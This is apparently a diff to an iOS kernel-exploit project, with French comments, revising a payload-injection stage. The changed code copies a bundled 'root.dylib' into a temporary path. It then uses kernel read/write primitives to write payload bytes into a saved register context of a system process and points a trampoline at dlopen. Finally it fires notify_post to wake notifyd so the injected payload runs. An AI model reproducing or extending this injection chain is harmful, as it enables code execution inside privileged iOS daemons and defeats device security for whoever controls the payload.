@@ -2141,16 +2141,41 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             const char *trampEnv = getenv("KRW_TRAMP");
             const char *trampName = (trampEnv && trampEnv[0]) ? trampEnv
                                                               : "creat";
+            // v243 : la dylib de charge utile est copiee dans le tmp du
+            // conteneur sous un nom d'une lettre : le chemin tient alors en
+            // 82 caracteres (11 qwords), la limite de la fenetre x[18..28].
+            NSString *tmpCourt = [NSTemporaryDirectory()
+                stringByReplacingOccurrencesOfString:@"/private"
+                                          withString:@""];
+            NSString *dylibCourt = [tmpCourt
+                stringByAppendingPathComponent:@"r"];
+            {
+                NSString *srcDylib = [[[NSBundle mainBundle] bundlePath]
+                    stringByAppendingPathComponent:@"root.dylib"];
+                NSData *d = [NSData dataWithContentsOfFile:srcDylib];
+                BOOL okCopy = d ? [d writeToFile:dylibCourt
+                                          atomically:YES] : NO;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_DYLIB_TMP chemin=%@ copie=%d octets=%lu",
+                    dylibCourt, okCopy ? 1 : 0,
+                    (unsigned long)d.length]];
+            }
+            // sans KRW_CMD : le chemin de la preuve pour creat, celui de
+            // la dylib pour dlopen
+            BOOL trampDlopen = (strcmp(trampName, "dlopen") == 0);
             const char *cmdEnv = getenv("KRW_CMD");
             NSString *cmdPath = (cmdEnv && cmdEnv[0])
-                ? [NSString stringWithUTF8String:cmdEnv] : @"/var/tmp/T";
+                ? [NSString stringWithUTF8String:cmdEnv]
+                : (trampDlopen ? dylibCourt : @"/var/tmp/T");
             // deux copies si la charge utile est courte : elles atterrissent en
             // ns+0 et ns+16, donc l'une est a coup sur a l'adresse passee dans
             // x0 (frameSP + 0x1c0).  Une seule copie si elle est longue (le
             // budget ANE ne tient pas) : on vise alors frameSP + 0x1b0, la
             // mesure de la reference du fork.
             size_t gCmdLen = strlen(cmdPath.fileSystemRepresentation);
-            int nCopies = (gCmdLen + 1 <= 16) ? 2 : 1;
+            // v243 : une seule copie.  La fenetre x[18..28] survit aux
+            // reveils, donc inutile de couvrir deux hypotheses de copie.
+            int nCopies = 1;
 
             int sig = 29;                     // v242 : choisi plus bas
             uint32_t bit = 1U << (sig - 1);    // v242 : recalcule plus bas
@@ -2587,8 +2612,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 if (canInject && safe(bNeon) && (bNeon & 0xf) == 0 &&
                     bSp > 0x10000) {
                     frameSP = (bSp - 0x3d0 - 0x80) & ~0xfULL;
-                    payloadAddr = frameSP +
-                        ((nCopies == 2) ? 0x1c0 : 0x1b0);
+                    // v243 : la fenetre x[18..28] du contexte sauvegarde
+                    // atterrit en mcontext + 18*8 = frameSP + 0x130
+                    // (mcontext est a frameSP + 0xa0, mesure du fork).
+                    payloadAddr = frameSP + 0x130;
                 } else {
                     [self writeRunLog:@"S42_REJET cadre invalide"];
                     canInject = NO;
@@ -2617,8 +2644,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             }
             uint64_t q0 = 0, q1 = 0;
             if (canInject) {
-                if (sR(bNeon + 16, &q0, 8) == KRWStatusOK) s42++;
-                if (sR(bNeon + 24, &q1, 8) == KRWStatusOK) s42++;
+                if (sR(bSaved + 0x98, &q0, 8) == KRWStatusOK) s42++;
+                if (sR(bSaved + 0xa0, &q1, 8) == KRWStatusOK) s42++;
                 // « id>/var/tmp/T » : q0 = 2f7261762f3e6469,
                 //                     q1 = 000000542f706d74
                 char exp[16];
@@ -2680,7 +2707,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             const char *cmd = cmdPath.fileSystemRepresentation;
             size_t cmdLen = strlen(cmd);
             int nq = (int)((cmdLen + 1 + 7) / 8);
-            if (nq > 16) nq = 16;
+            if (nq > 11) nq = 11;      // 88 octets : x[18..28]
             uint64_t payload[32];
             memset(payload, 0, sizeof(payload));
             for (int c = 0; c < nCopies; c++) {
@@ -2691,7 +2718,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             if (canInject) {
                 krw_transport_quiesce(3000);
                 for (int k = 0; k < total; k++) {
-                    if (sWb(bNeon + 16 + (uint64_t)k * 8, payload[k]) ==
+                    if (sWb(bSaved + 0x98 + (uint64_t)k * 8,
+                            payload[k]) ==
                         KRWStatusOK) {
                         wP++;
                     }
@@ -2704,6 +2732,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     @"q0=%#llx q1=%#llx adresse=%#llx trampoline=%s ops=%d",
                     wP, total, nCopies, nq, wS, wA, payload[0], payload[1],
                     payloadAddr, trampName, s42]];
+                // v243 : le reveil deterministe.  notifyd se reveille sur un
+                // notify_post : la livraison arrive alors juste apres le
+                // declencheur, donc la charge utile est intacte.  (Le fork
+                // fait la meme chose, sauf pour fseventsd qui n'ecoute pas
+                // les notifications.)
+                uint32_t nPost = notify_post("com.apple.Terminus.wake");
+                nPost |= notify_post("com.apple.system.powerstate");
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_REVEIL notify_post=%u", nPost]];
                 if (wP < total || wS != KRWStatusOK || wA != KRWStatusOK) {
                     [self writeRunLog:@"S42_RAFALE_INCOMPLETE"];
                     canInject = NO;
